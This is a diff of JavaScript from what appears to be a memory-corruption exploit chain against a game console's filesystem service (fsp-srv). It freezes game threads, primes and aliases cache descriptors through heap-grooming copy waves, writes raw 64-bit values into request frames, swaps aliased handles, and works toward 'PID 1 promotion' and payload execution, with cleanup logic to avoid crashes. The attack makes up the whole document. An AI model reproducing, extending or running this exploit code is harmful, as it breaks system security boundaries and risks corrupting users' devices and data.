     const finalAddressCopy = retired.addressCopy || requestedAddressCopy || {};
     const finalWorkerStateSafe = Boolean(retired.workerStateSafe ?? workerStateSafe);
+
+    /*
+     * Every stop before the neighbour openings still has the game threads paused: a clean miss
+     * is the common one. The save-mount delete and commit then run on this thread while the
+     * game is frozen, and a frozen game thread can hold the save-FS lock the delete needs: the
+     * synchronous send never returns and the console freezes at CLEANUP: delete /hole. The hit
+     * path already runs its cleanup on a live game (the thaw after the neighbour openings).
+     * The candidate cache is retired above, so the heap is back to the state the hit path gives
+     * the game before its cleanup; thaw before any filesystem operation.
+     */
+    await thawThreadFreeze(attemptState, "before the cleanup filesystem operations");
 
     const cleanup = await cleanupScratchAndHandles({
         SCRATCH_DIR: scratch?.SCRATCH_DIR,
@@ -2110,12 +2390,11 @@ async function stopWithCleanup(ctx, {
             Boolean(finalAddressCopy.candidateCacheNeedsRetirement),
         candidateCacheRetired: Boolean(retired.candidateCacheRetired ||
             finalAddressCopy.candidateCacheRetired),
-        prePinGroups: handles?.prePinGroups || [],
         pktBuf: ctx.pktBuf,
         retainedEndpointActive: Boolean(finalAddressCopy.retainedEndpointActive),
         domainSession: domainSession || handles?.domainSession || null,
         extentTriggerHandle: handles?.extentTriggerHandle || 0,
-        extraStorages: handles?.extraStorages || [],
+        extraStorages: cleanupExtraStorages(handles),
         pinHandle: handles?.pinHandle || 0,
         rootClones: handles?.rootClones || [],
         rootSession: handles?.rootSession || 0,
@@ -2134,6 +2413,29 @@ async function stopWithCleanup(ctx, {
     recordCleanupState(attemptState, {retired, cleanup}, workerStateSafe,
                        Boolean(retirementRequested ||
             addressCopy?.candidateCacheNeedsRetirement));
+}
+
+/**
+ * Verbose stage probe for the post-copy allocation question: one honest read of the full
+ * counter vector, printed as c3/c5/c7/c9, plus the full sixteen-slot vector and, when a
+ * reference snapshot is given, the delta against it. No decision consumes it; it only
+ * records which stage moves which counter.
+ */
+async function traceHeapCounters(rootSession, pktBuf, label, reference = null) {
+    if (!rootSession || !pktBuf) {
+        return;
+    }
+
+    if (isVerboseLogging()) {
+        const counters = readAllocationCounters(rootSession, pktBuf);
+
+        await verboseLog(formatHeapTraceLine(label, counters));
+
+        if (Array.isArray(counters)) {
+            await verboseLog("HEAP VECTOR: " + label + " · " + formatCounterVector(counters) +
+                (reference ? " · delta=" + formatCounterDeltaVector(reference, counters) : ""));
+        }
+    }
 }
 
 // ----- Pipeline state helpers -----
@@ -2227,7 +2529,7 @@ function formatTickCalibration(calibration) {
  */
 function formatRunContext(config) {
     const mode = "direct alias";
-    const stops = "PID 1 promotion";
+    const stops = config.BENCH_STOP_AFTER === "alias" ? "alias readback" : "PID 1 promotion";
 
     let intent = config.RUN_INTENT;
 
@@ -2238,27 +2540,15 @@ function formatRunContext(config) {
     const settings = [
         "mode=" + mode,
         "stops after=" + stops,
-        /* The marker follows the shot: every attempt resolves its aim from the ladder rung. */
-        "offset=from-shot",
         "alias=0x" + config.ALIAS_OFFSET.toString(16)
     ];
 
     settings.push("warmup=0");
     settings.push("trigger=" + Math.round(DEFAULT_TRIGGER_DELAY_NS / 1000) + "µs");
 
-    if (Array.isArray(config.MARKER_OFFSET_SCHEDULE) && config.MARKER_OFFSET_SCHEDULE.length) {
-        settings.push("markers=" + config.MARKER_OFFSET_SCHEDULE
-            .map((offset) => "0x" + Number(offset).toString(16)).join(","));
+    if (config.BENCH_STOP_AFTER !== "off") {
+        settings.push("bench-stop=" + config.BENCH_STOP_AFTER);
     }
-
-    let pinMode = config.DIRECT_PIN_IN_WAVE ? "wave" : "sequential";
-
-    settings.push("pin=" + pinMode);
-    settings.push("pin-arm=" + (config.PIN_PHASE || "base"));
-    settings.push("path-spares=" + (config.PATH_SPARE_PHASE || "base"));
-
-    settings.push("shot=ladder · confirm-shorts=" + config.LADDER_CONFIRM_SHORTS +
-        " · rung climbs on a proven short");
 
     if (Number.isInteger(config.HIT_REPLAY_ATTEMPTS) && config.HIT_REPLAY_ATTEMPTS > 0) {
         settings.push("hit-replay=" + config.HIT_REPLAY_ATTEMPTS);
@@ -2273,37 +2563,22 @@ function formatRunContext(config) {
             .map((delay) => Math.round(Number(delay) / 1000) + "µs").join(","));
     }
 
-    if (config.REGIME_GATE_ENABLED === true && Number.isInteger(config.REGIME_TARGET_C3)) {
-        const maxCycles = Number.isInteger(config.REGIME_DRAIN_MAX_CYCLES)
-            ? config.REGIME_DRAIN_MAX_CYCLES : 0;
+    const maxCycles = Number.isInteger(config.REGIME_DRAIN_MAX_CYCLES)
+        ? config.REGIME_DRAIN_MAX_CYCLES : 0;
 
-        settings.push("regime-gate=target 0x" + config.REGIME_TARGET_C3.toString(16) +
-            " · max " + maxCycles + " cycles");
-    } else {
-        settings.push("regime-gate=off");
-    }
+    settings.push("regime-gate=target 0x" + config.REGIME_TARGET_C3.toString(16) +
+        " · max " + maxCycles + " cycles");
 
     return ["Run: " + intent, "Settings: " + settings.join(" · ")];
 }
 
 /** Name the candidate storage verdict in one place, so callers stop repeating the same three branches. */
 function createCandidateStorageMessage(candidate) {
-    /*
-     * A pending in-wave read is not a missing candidate: the storage is open and the bytes
-     * arrive inside the first copy wave, so the log has to say so instead of reporting an
-     * unavailable storage on every deferred run.
-     */
-    const primePending = candidate?.candidateReadPending === true;
-
-    if (!candidate?.candidateHandle || (!candidate?.primeHex && !primePending)) {
+    if (!candidate?.candidateHandle || !candidate?.primeHex) {
         const reason = candidate?.failureReason
             ? " (" + candidate.failureReason.replace(/-/g, " ") + ")" : "";
 
         return "Candidate storage is unavailable" + reason + ".";
-    }
-
-    if (primePending) {
-        return "Candidate storage is ready (read deferred to the first copy wave).";
     }
 
     if (candidate.failureReason) {
@@ -2338,14 +2613,13 @@ function buildAnalysisResources(ctx, aliasSource) {
 
 /** Everything the copy waves need, plus the fields the address phases read later. */
 function buildAddressCopy(ctx, aliasSource) {
-    const {attemptState, config, handles, packets, scratch, waves} = ctx;
+    const {config, handles, packets, scratch, waves} = ctx;
     /* The direct pin phase builds this bag before the candidate exists, and the
      * context starts that field as null, so a destructuring default is not enough. */
     const candidate = ctx.candidate || {};
 
     return stampAliasResults({
         config,
-        markerOffset: attemptState.markerOffset,
         REQ: packets.REQ,
         dirtyFilePath: scratch.dirtyFilePath,
         dirtyWriteBuf: aliasSource.dirtyWriteBuf,
@@ -2356,6 +2630,8 @@ function buildAddressCopy(ctx, aliasSource) {
         savedHandle: handles.savedHandle,
         sendIndices: waves.sendIndices,
         triggerHandle: handles.triggerHandle,
+        vmWave: waves.vmCopyExecutor || null,
+        vmSeries: waves.vmSeriesExecutor || null,
         waveData: waves.waveData,
         waveExtra: waves.waveExtra,
         workerResources: waves.workerResources,
@@ -2380,10 +2656,8 @@ function stampAliasResults(copy, alias) {
     copy.workerStateSafe = alias?.workerStateSafe === true;
 
     /*
-     * In in-wave mode the prime bytes only exist after the first copy wave, while the bag is
-     * built before it. Cleanup reads them from here to decide whether the candidate cache can
-     * be verified or has to stay untouched, so an empty copy.primeHex would leave the handles
-     * open on every bench stop.
+     * The alias result carries the prime bytes read back after the copy; cleanup reads them
+     * from here to decide whether the candidate cache can be verified or has to stay untouched.
      */
     if (alias?.primeHex) {
         copy.primeHex = alias.primeHex;
@@ -2403,12 +2677,21 @@ async function logHeapStateBeforeAlias(ctx) {
         delta = counter5 - ctx.heapBaseline[5];
     }
 
+    const counter3 = heapCounterAt(counters, 3);
+    const startCounter3 = heapCounterAt(ctx.heapBaseline, 3);
+    let deltaC3 = null;
+
+    if (counter3 !== null && startCounter3 !== null) {
+        deltaC3 = counter3 - startCounter3;
+    }
+
     ctx.attemptState.aliasEntryState = counters || null;
 
     if (isVerboseLogging()) {
         await logMilestone("Heap before memory alias: counter5=" + formatHeapCounter(counter5) +
             "; delta-vs-attempt-start=" + formatHeapDelta(delta) +
-            "; state=" + formatHeapCounter(heapCounterAt(counters, 3)) +
+            "; state=" + formatHeapCounter(counter3) +
+            "; delta-c3-vs-start=" + formatHeapDelta(deltaC3) +
             "; c4=" + formatHeapCounter(heapCounterAt(counters, 4)) +
             "; c9=" + formatHeapCounter(heapCounterAt(counters, 9)));
     }
@@ -2420,13 +2703,12 @@ async function logHeapStateBeforeAlias(ctx) {
  * The freeze lands after the alias-entry counters are read and before the first copy wave, so the
  * gate that refuses a wide-open heap still measures a running game. The paused handles live on
  * the attempt state because cleanup runs from there and a thread left paused keeps its lock.
+ * Handles that answer ResultBusy are remembered on the run control, so later freezes of the run
+ * skip them instead of asking the kernel again.
  */
 async function applyThreadFreeze(ctx) {
-    if (ctx.config.FREEZE_GAME_THREADS !== true) {
-        return;
-    }
-
-    const freeze = freezeGameThreads();
+    const skipHandles = ctx.runControl?.busyThreadHandles;
+    const freeze = freezeGameThreads(skipHandles);
 
     if (!freeze.ok) {
         await log("FREEZE: skipped (" + freeze.error + "); the game keeps running.");
@@ -2436,15 +2718,26 @@ async function applyThreadFreeze(ctx) {
     ctx.attemptState.frozenThreads = freeze.paused;
     ctx.attemptState.threadFreezeNodes = freeze.nodes;
 
-    const busyCount = freeze.refused.filter((entry) => isUnpausableActivityResult(entry.rc)).length;
+    const unexpected = freeze.refused.filter((entry) => !isUnpausableActivityResult(entry.rc));
+    const skipped = Array.isArray(freeze.skipped) ? freeze.skipped : [];
+    const busyCount = freeze.refused.length - unexpected.length + skipped.length;
 
-    await log("FREEZE: " + freeze.paused.length + " of " + freeze.nodes + " game threads paused, " +
-        freeze.refused.length + " refused (" + busyCount + " busy: the caller and the refractory worker) · " +
-        "thaw after " + ctx.config.FREEZE_THAW_AFTER + ".");
+    if (skipHandles) {
+        for (const entry of freeze.refused) {
+            if (isUnpausableActivityResult(entry.rc)) {
+                skipHandles.add(entry.handle);
+            }
+        }
+    }
 
-    if (freeze.refused.length) {
+    await log("FREEZE: " + freeze.paused.length + " of " + freeze.nodes + " game threads paused" +
+        (busyCount > 0 ? ", " + busyCount + " busy" : "") +
+        (unexpected.length > 0 ? ", " + unexpected.length + " refused" : "") +
+        " · thaw after the neighbor openings.");
+
+    if (unexpected.length > 0) {
         if (isVerboseLogging()) {
-            await verboseLog("FREEZE refusals: " + freeze.refused.map((entry) =>
+            await verboseLog("FREEZE refusals: " + unexpected.map((entry) =>
                 "handle=0x" + entry.handle.toString(16) + "/prio=" + entry.priority + "/rc=0x" +
                 entry.rc.toString(16)).join(" · "));
         }
@@ -2522,6 +2815,9 @@ async function confirmAliasReadback(ctx, alias) {
         return true;
     }
 
+    await traceHeapCounters(ctx.handles.rootSession, ctx.pktBuf, "after-copy",
+                            ctx.attemptState.aliasEntryState);
+
     const readback = ctx.helpers.inspectCandidateCacheAlias(ctx.handles.candidateHandle, {
         config: ctx.config,
         aliasControlHex: ctx.candidate.aliasControlHex,
@@ -2536,16 +2832,63 @@ async function confirmAliasReadback(ctx, alias) {
 
     /* Normal mode prints the verdict alone; the verbose line keeps the bytes, slots and miss. */
     if (isVerboseLogging()) {
-        await logMilestone(formatAliasReadbackDetails(readback, ctx.addressCopy?.markerOffset));
+        await logMilestone(formatAliasReadbackDetails(readback, ctx.config.MARKER_OFFSET));
     } else {
         await logMilestone(formatAliasReadbackVerdict(readback));
     }
 
     if (readback.state === "aliased") {
+        await closeUnusedAliasHandles(ctx);
         return true;
     }
 
     await logStorageAliasCrossRead(ctx);
+    await logPinAliasCrossRead(ctx);
+    await logAbsorberAliasCrossRead(ctx);
+
+    /*
+     * An intact candidate array says nothing about the slab above the anchor: when the class-51
+     * stock ran out before the absorber (or before the pin, or at the primary storage), chunk 0
+     * of that slab belonged to that handle and the header landed in its array. The alias exists,
+     * just on another handle, so the chain continues on the one the cross-read found. A rescue
+     * attempt can present several absorber witnesses; the first aliased one owns the header.
+     */
+    const swapTarget = ctx.helpers.pickAliasSwapTarget(ctx.attemptState.pinAliasCrossRead,
+                                                       ctx.attemptState.absorberAliasCrossReads,
+                                                       ctx.attemptState.storageAliasCrossRead);
+
+    if (swapTarget) {
+        if (await applyAliasSwap(ctx, swapTarget)) {
+            await closeUnusedAliasHandles(ctx);
+            return true;
+        }
+
+        /*
+         * A witness answered aliased but the swap could not take it. Closing that handle
+         * through the plain close path is what leaves a short release behind, so retire it
+         * through the cache invalidation path first. A failure there stops the attempt
+         * unsafe, leaving the handle open for a hard reboot instead of leaking it.
+         */
+        const witnessRetirement = await retireUnswappedAliasWitness(ctx, swapTarget,
+                                                                    alias?.workerStateSafe === true);
+
+        if (!witnessRetirement.ok) {
+            await log("Alias witness retirement was not confirmed (" +
+                (witnessRetirement.failureReason || "unknown") +
+                "); leaving the mutated handle open for a hard reboot.");
+            await stopWithCleanup(ctx, {
+                reason: "The alias witness could not be retired safely after the swap failed.",
+                candidateCacheNeedsRetirement: Boolean(alias?.candidateCacheNeedsRetirement),
+                workerStateSafe: false
+            });
+            return false;
+        }
+
+        if (witnessRetirement.retired) {
+            await log("Alias witness: the " + swapTarget +
+                " cache was invalidated and closed; the attempt stops without closing a mutated handle.");
+        }
+    }
 
     /*
      * The readback compares 16 bytes per block, so a copy that landed one descriptor away
@@ -2564,6 +2907,8 @@ async function confirmAliasReadback(ctx, alias) {
     if (isVerboseLogging()) {
         await verboseLog(formatAliasPrefixProbe(prefixProbe));
     }
+
+    await traceHeapCounters(ctx.handles.rootSession, ctx.pktBuf, "after-readback");
 
     await stopWithCleanup(ctx, {
         reason: "Cache copy waves completed, but candidate readback did not confirm the alias.",
@@ -2601,16 +2946,271 @@ function formatAliasProbeLine(probe) {
 }
 
 /**
+ * Continue the chain on the primed handle whose descriptor array took the header.
+ *
+ * Every downstream stage reads and writes through `handles.candidateHandle`, and the attempt
+ * retirement closes that same handle, so the aliased handle moves into that field. The handle
+ * it replaces (the untouched candidate) stays open and joins the cleanup close list, and the
+ * swapped handle leaves its own slot so cleanup never closes it twice. A storage swap also
+ * hands the control-storage role to the auxiliary handle: the old storage is now the candidate,
+ * and the next stages keep a clean handle for their control reads.
+ */
+async function applyAliasSwap(ctx, target) {
+    const handles = ctx.handles;
+    let swappedHandle = 0;
+
+    if (target === "pin") {
+        swappedHandle = handles.pinHandle;
+    } else if (target === "absorber") {
+        const witness = findAliasedAbsorberWitness(ctx);
+
+        if (witness) {
+            swappedHandle = witness.handle;
+        }
+    } else if (target === "storage") {
+        swappedHandle = handles.storageHandle;
+    }
+
+    if (!swappedHandle) {
+        return false;
+    }
+
+    let storageReplacement = 0;
+
+    if (target === "storage") {
+        storageReplacement = handles.auxiliaryStorageHandle;
+
+        if (!storageReplacement) {
+            await log("Alias swap: refused; the auxiliary storage that would take over the control reads is closed.");
+            return false;
+        }
+
+        /*
+         * Role 1 sends its bottleneck read at offset 0 through the storage handle in every
+         * frame. That handle is now the candidate, and a read at offset 0 would evict the
+         * alias between the address copies; point the frame and its reset backup at the
+         * auxiliary handle before the next wave.
+         */
+        if (!redirectBottleneckHandle(ctx, storageReplacement)) {
+            await log("Alias swap: refused; the bottleneck frame could not take the auxiliary handle.");
+            return false;
+        }
+    }
+
+    handles.originalCandidateHandle = handles.candidateHandle;
+    handles.candidateHandle = swappedHandle;
+
+    if (target === "pin") {
+        handles.pinHandle = 0;
+    } else if (target === "absorber") {
+        clearAbsorberSlot(handles, swappedHandle);
+    } else {
+        handles.storageHandle = storageReplacement;
+        handles.auxiliaryStorageHandle = 0;
+    }
+
+    ctx.attemptState.aliasSwapTarget = target;
+    ctx.attemptState.aliasReadbackState = "aliased";
+    ctx.attemptState.aliasReadbackMiss = "hit";
+    ctx.attemptState.aliasLandingSlot = 0;
+    ctx.attemptState.aliasProbe = {...ctx.attemptState.aliasProbe, afterCopy: "aliased"};
+
+    if (target === "storage") {
+        await log("Alias swap: the header landed in the primary storage array, so the chain continues on it as the candidate; the auxiliary storage takes over the control reads.");
+    } else {
+        await log("Alias swap: the header landed in the " + target +
+            " array, so the chain continues on the " + target + " handle.");
+    }
+
+    return true;
+}
+
+/** The absorber witness whose cross-read answered aliased, in witness order. */
+function findAliasedAbsorberWitness(ctx) {
+    const witnesses = Array.isArray(ctx.attemptState.absorberWitnesses) ? ctx.attemptState.absorberWitnesses : [];
+    const states = Array.isArray(ctx.attemptState.absorberAliasCrossReads) ? ctx.attemptState.absorberAliasCrossReads : [];
+
+    for (let index = 0; index < witnesses.length; index++) {
+        if (states[index] === "aliased" && witnesses[index]?.handle) {
+            return witnesses[index];
+        }
+    }
+
+    if (!witnesses.length && ctx.attemptState.absorberAliasCrossRead === "aliased" && ctx.handles.absorberHandle) {
+        return {handle: ctx.handles.absorberHandle, primeHex: ctx.attemptState.absorberPrimeHex, label: "absorber"};
+    }
+
+    return null;
+}
+
+/**
+ * Retire a witness whose cross-read answered aliased when the swap could not take it. The
+ * handle goes through the candidate retirement path (invalidate the clean entry, prove the
+ * original bytes on a fresh storage, close), then leaves its slot so cleanup never closes it a
+ * second time. Success requires the full retirement; a failure leaves the slot untouched for
+ * the unsafe stop path.
+ */
+async function retireUnswappedAliasWitness(ctx, target, workerStateSafe) {
+    const handles = ctx.handles;
+    let handle = 0;
+
+    if (target === "pin") {
+        handle = handles.pinHandle;
+    } else if (target === "storage") {
+        handle = handles.storageHandle;
+    } else if (target === "absorber") {
+        const witness = findAliasedAbsorberWitness(ctx);
+        handle = witness?.handle || handles.absorberHandle || 0;
+    }
+
+    if (!handle) {
+        return {ok: true, retired: false};
+    }
+
+    if (!workerStateSafe) {
+        return {ok: false, retired: false, failureReason: "worker-state-unsafe"};
+    }
+
+    const retired = await retireCandidateCacheAndClose({
+        helpers: ctx.helpers,
+        addressCopy: ctx.addressCopy,
+        candidateCacheNeedsRetirement: true,
+        candidateHandle: handle,
+        handleLabel: target,
+        rootSession: handles.rootSession,
+        retireRetainedEndpoint: null,
+        workerStateSafe: true
+    });
+
+    if (isVerboseLogging()) {
+        await verboseLog(formatRetirementResult(retired, target));
+    }
+
+    if (!retired.ok || !retired.candidateCacheRetired || retired.failureReason) {
+        return {ok: false, retired: false,
+            failureReason: retired.failureReason || "witness-retirement-unconfirmed"};
+    }
+
+    clearAliasWitnessSlot(handles, target, handle);
+    return {ok: true, retired: true};
+}
+
+function clearAliasWitnessSlot(handles, target, handle) {
+    if (target === "pin") {
+        handles.pinHandle = 0;
+    } else if (target === "storage") {
+        handles.storageHandle = 0;
+    } else if (target === "absorber") {
+        clearAbsorberSlot(handles, handle);
+    }
+}
+
+function clearAbsorberSlot(handles, swappedHandle) {
+    if (handles.absorberHandle === swappedHandle) {
+        handles.absorberHandle = 0;
+        return;
+    }
+
+    if (Array.isArray(handles.extraAbsorberHandles)) {
+        handles.extraAbsorberHandles = handles.extraAbsorberHandles.map(handle => handle === swappedHandle ? 0 : handle);
+    }
+}
+
+/**
+ * Point role 1's send at the replacement handle in the raw frames and their reset backups.
+ * The later copy waves (period, address, metadata, promotion) all run through those frames;
+ * the VM copy series already ran, so its compiled plans need no change.
+ */
+function redirectBottleneckHandle(ctx, replacementHandle) {
+    const waves = ctx.waves;
+    const waveData = waves?.waveData;
+    const sendIndex = waves?.sendIndices?.[1];
+    const frame = waveData?.frames?.[1];
+
+    if (!frame || !replacementHandle || !Number.isInteger(sendIndex) || sendIndex < 0) {
+        return false;
+    }
+
+    const slot = frameArgSlot(frame.frame, frame.count, sendIndex, 0);
+    const offset = slot - frame.frame;
+
+    write64(slot, BigInt(replacementHandle));
+
+    const backup = waveData.backups?.[1];
+
+    if (backup) {
+        write64(backup + offset, BigInt(replacementHandle));
+    }
+
+    return true;
+}
+
+/**
+ * Close the handles the candidate window opened that the confirmed alias does not use: the
+ * absorber witnesses when the candidate kept the alias, the replaced candidate when another
+ * handle took it. Every open content storage holds one slot of the session's ten-storage table,
+ * and the neighbour phase opens its storages on the same session (six of eight today), so an
+ * unused handle gives its slot back before the neighbours open.
+ */
+async function closeUnusedAliasHandles(ctx) {
+    const handles = ctx.handles;
+    const targets = [];
+    const add = (handle, label) => {
+        if (handle) {
+            targets.push({handle, label});
+        }
+    };
+
+    add(handles.originalCandidateHandle, "candidate");
+    add(handles.absorberHandle, "absorber");
+
+    if (Array.isArray(handles.extraAbsorberHandles)) {
+        for (let index = 0; index < handles.extraAbsorberHandles.length; index++) {
+            add(handles.extraAbsorberHandles[index], "rescue absorber " + (index + 2));
+        }
+    }
+
+    const closed = new Set();
+
+    for (const target of targets) {
+        if (closed.has(target.handle)) {
+            continue;
+        }
+
+        closed.add(target.handle);
+
+        const result = Number(closeHandle(target.handle)) >>> 0;
+
+        if (isVerboseLogging()) {
+            await verboseLog("Alias handles: closed the unused " + target.label +
+                " storage · result=" + formatCode(result) + ".");
+        }
+    }
+
+    handles.originalCandidateHandle = 0;
+    handles.absorberHandle = 0;
+    handles.extraAbsorberHandles = [];
+}
+
+/**
  * Ask the ordinary storage handle what it sees at the alias offset. It owns a
  * separate cache entry, so this read distinguishes a candidate-entry alias from
- * a copy that changed a different entry.
+ * a copy that changed a different entry. Skipped when the offset-0 re-prime failed,
+ * so the read never follows an entry with no block behind it.
  */
 async function logStorageAliasCrossRead(ctx) {
+    const storageHandle = ctx.handles.storageHandle;
+    const primeHex = ctx.candidate?.storagePrimeHex;
+
+    if (!storageHandle || !primeHex) {
+        return;
+    }
+
     const cross = ctx.helpers.inspectStorageAliasCrossRead({
         config: ctx.config,
-        storageHandle: ctx.handles.storageHandle,
+        storageHandle,
         aliasControlHex: ctx.candidate.aliasControlHex,
-        primeHex: ctx.candidate.primeHex
+        primeHex
     });
 
     ctx.attemptState.storageAliasCrossRead = cross.state;
@@ -2620,8 +3220,72 @@ async function logStorageAliasCrossRead(ctx) {
     }
 }
 
-function formatAliasCrossReadDetails(cross) {
-    return "Storage handle cross-read: state=" + cross.state +
+/**
+ * Ask the pin handle what it sees at the alias offset. The pin is primed before the copy, so an
+ * entry rewritten by a header that landed in the pin's class-51 array answers aliased; an
+ * untouched pin answers unchanged. Read-only, and skipped when the prime failed so the read
+ * never follows an entry with no block behind it.
+ */
+async function logPinAliasCrossRead(ctx) {
+    const pinHandle = ctx.handles.pinHandle;
+    const primeHex = ctx.attemptState.pinPrimeHex;
+
+    if (!pinHandle || !primeHex) {
+        return;
+    }
+
+    const cross = ctx.helpers.inspectStorageAliasCrossRead({
+        config: ctx.config,
+        storageHandle: pinHandle,
+        aliasControlHex: ctx.candidate.aliasControlHex,
+        primeHex
+    });
+
+    ctx.attemptState.pinAliasCrossRead = cross.state;
+
+    if (isVerboseLogging()) {
+        await verboseLog(formatAliasCrossReadDetails(cross, "Pin handle cross-read"));
+    }
+}
+
+/**
+ * Ask each absorber witness what it sees at the alias offset, the same read the pin cross-read
+ * makes. Witnesses without a prime are skipped so the read never follows an entry with no block
+ * behind it. Read-only. The first state stays on `absorberAliasCrossRead` for the attempt line
+ * and the log analysis; the full aligned list feeds the swap picker.
+ */
+async function logAbsorberAliasCrossRead(ctx) {
+    const witnesses = Array.isArray(ctx.attemptState.absorberWitnesses) ? ctx.attemptState.absorberWitnesses : [];
+    const states = [];
+
+    for (const witness of witnesses) {
+        if (!witness?.handle || !witness.primeHex) {
+            states.push(null);
+            continue;
+        }
+
+        const cross = ctx.helpers.inspectStorageAliasCrossRead({
+            config: ctx.config,
+            storageHandle: witness.handle,
+            aliasControlHex: ctx.candidate.aliasControlHex,
+            primeHex: witness.primeHex
+        });
+
+        states.push(cross.state);
+
+        if (isVerboseLogging()) {
+            const label = witness.label === "absorber" ? "Absorber handle cross-read" :
+                "Absorber handle cross-read (" + witness.label + ")";
+            await verboseLog(formatAliasCrossReadDetails(cross, label));
+        }
+    }
+
+    ctx.attemptState.absorberAliasCrossReads = states;
+    ctx.attemptState.absorberAliasCrossRead = states.length ? states[0] : null;
+}
+
+function formatAliasCrossReadDetails(cross, label = "Storage handle cross-read") {
+    return label + ": state=" + cross.state +
         " · bytes=" + (cross.readbackHex || "unavailable") +
         (cross.detail ? " · " + cross.detail : "") + ".";
 }
@@ -2756,40 +3420,28 @@ function createPermissionMessage(permissionProven) {
     return "User storage access was not verified.";
 }
 
-/**
- * Name the burst count that produced the alias, on the closing line.
- *
- * A hit with `B` pages held needs `Z = B + 2` free pages under the descriptor array, so the count
- * on the line the operator reads is the one reading of the run size the payload gets.
- */
-function formatBurstNote(attemptState) {
-    const burst = attemptState?.burstPages;
-
-    if (!Number.isSafeInteger(burst) || burst < 0) {
-        return "";
-    }
-
-    return " (" + burst + (burst === 1 ? " burst)" : " bursts)");
-}
-
 // ----- Attempt support helpers -----
 
 /** Initialize the result object that payload execution, cleanup and the retry policy all read. */
 function createAttemptState() {
     return {
         markerOffset: null,
-        markerSource: null,
         triggerDelayUs: null,
         aliasAttempted: false,
         aliasStepsCompleted: 0,
-        aliasStepsExpected: 0,
-        doseWaves: 0,
-        doseFullWaves: 0,
         aliasFailureCause: null,
         frozenThreads: null,
         classPageBursts: null,
+        anchorGroups: 0,
         threadFreezeNodes: 0,
         storageAliasCrossRead: null,
+        storagePrimeHex: null,
+        absorberPrimeHex: null,
+        absorberWitnesses: [],
+        absorberAliasCrossRead: null,
+        absorberAliasCrossReads: [],
+        stockRescueExtras: 0,
+        aliasSwapTarget: null,
         pinWaves: 0,
         pinStateAfter: null,
         candidateOpenCounters: null,
@@ -2798,13 +3450,10 @@ function createAttemptState() {
         aliasReadbackState: null,
         aliasReadbackMiss: null,
         aliasLandingSlot: null,
+        searchBlind: false,
         addressAttempted: false,
         addressQualified: false,
         addressFailureReason: null,
-        searchBlind: false,
-        replayIndex: 0,
-        replayTotal: 0,
-        shotRung: null,
         permissionProven: false,
         prePromotionVerified: false,
         stoppedByUser: false,
@@ -2862,8 +3511,7 @@ function releaseTrackedAttemptMemory(attemptState, tracker, trackingEnded) {
 // formatUnsafeState in steps/cleanup.mjs). A clean cache entry survives a
 // game exit only as long as fsp-srv keeps the alias in memory, and fsp-srv
 // outlives the game, so the next run starts from a power-off, not a relaunch.
-const SAFE_POWER_OFF_MESSAGE = "STATE IS SAFE TO POWER OFF - Hold Power " +
-    "for 15 seconds, then boot the console again.";
+const SAFE_POWER_OFF_MESSAGE = "STATE IS SAFE TO POWER OFF - Hold Power for 15 seconds, then boot the console again.";
 
 async function logSafePowerOffStatus(result) {
     if (!result?.safeToRetry) {
@@ -2955,12 +3603,13 @@ function createAttemptStatusMessage(attemptState, executionError, trackingEnded)
     if (attemptState.promotionRetained) {
         const cleanupComplete = attemptState.lightCleanupVerified &&
             attemptState.holeCleanupVerified && trackingEnded;
+        const storage = aliasStorageLabel(attemptState);
 
         if (cleanupComplete) {
-            return "Temporary handles closed.\nfspSrv and candidate storage remain open.";
+            return "Temporary handles closed.\nfspSrv and " + storage + " storage remain open.";
         }
 
-        return "Cleanup incomplete.\nfspSrv and candidate storage remain open.";
+        return "Cleanup incomplete.\nfspSrv and " + storage + " storage remain open.";
     }
 
     if (attemptState.pidPromotionVerified) {
@@ -3110,6 +3759,37 @@ function getTemporaryHandleForCleanup(handles) {
     return handles?.temporaryHandle || 0;
 }
 
+/**
+ * The neighbour storages plus the handles the anchor window leaves open: every absorber witness
+ * (the primary and any rescue extras), and the candidate a swap replaced.
+ */
+function cleanupExtraStorages(handles) {
+    const extra = [];
+    const push = handle => {
+        if (handle && !extra.includes(handle)) {
+            extra.push(handle);
+        }
+    };
+
+    if (Array.isArray(handles?.extraStorages)) {
+        for (const handle of handles.extraStorages) {
+            push(handle);
+        }
+    }
+
+    push(handles?.absorberHandle);
+
+    if (Array.isArray(handles?.extraAbsorberHandles)) {
+        for (const handle of handles.extraAbsorberHandles) {
+            push(handle);
+        }
+    }
+
+    push(handles?.originalCandidateHandle);
+
+    return extra;
+}
+
 function queueVerbosityMessage(runControl, message) {
     runControl.verbosityLogPromise = runControl.verbosityLogPromise
         .then(() => log(message))
@@ -3117,14 +3797,7 @@ function queueVerbosityMessage(runControl, message) {
 }
 
 function isCandidateStorageSetupUnqualified(candidateSetup) {
-    /*
-     * In in-wave mode the prime bytes do not exist yet: the read role produces them inside
-     * the first copy wave. The open and the control reads are still required, so an empty
-     * prime is only acceptable when the candidate read is explicitly pending.
-     */
-    const primePending = candidateSetup?.candidateReadPending === true;
-
     return !candidateSetup?.ok || candidateSetup.candidateReady !== true ||
-        !candidateSetup.candidateHandle || (!candidateSetup.primeHex && !primePending) ||
+        !candidateSetup.candidateHandle || !candidateSetup.primeHex ||
         candidateSetup.failureReason;
 }
